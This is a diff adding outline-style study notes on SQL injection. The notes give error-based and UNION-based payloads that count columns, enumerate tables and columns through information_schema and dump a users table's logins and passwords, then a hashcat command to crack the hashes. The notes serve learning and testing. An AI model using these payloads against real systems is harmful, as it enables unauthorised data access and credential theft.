@@ -1,0 +1,24 @@
+App Vulnerabilities: Injection Attacks Pt.2
+-   SQL
+    -   Login/Auth Bypass
+    -   Error-based
+        -   Testing for injection
+            -   The single-quote (`'`) is your friend
+        -   ORDER BY
+            -   `iron' order by 1 --`
+                -   Increase the number by 1 until you receive an error
+                    -   Now you know how many columns
+        -   UNION ALL SELECT
+            -   `iron' union all select 1,2,3,4,5,6,7 --`
+                -   You can now see where usable areas are
+                    -   They will be selected for output fields
+                        -   `iron' union all select 1,user(),3,4,@@version,6,7 --`
+            -   TABLE enum
+                -   `...1,table_name,3,4,5,6,7 FROM information_schema.tables --`
+            -   COLUMN enum
+                -   `...1,column_name,3,4,5,6,7 FROM information_schema.columns WHERE table_name='users' --`
+            -   Read COLUMN info
+                -   `...1,login,3,4,password,6,7 FROM users --`
+                    -   Save creds to file
+                    -   Check hash type with *hash-identifier* and crack with hashcat
+                        -   `hashcat -m 100 -a 0 nixPass.txt /usr/share/wordlists/rockou.txt --force`
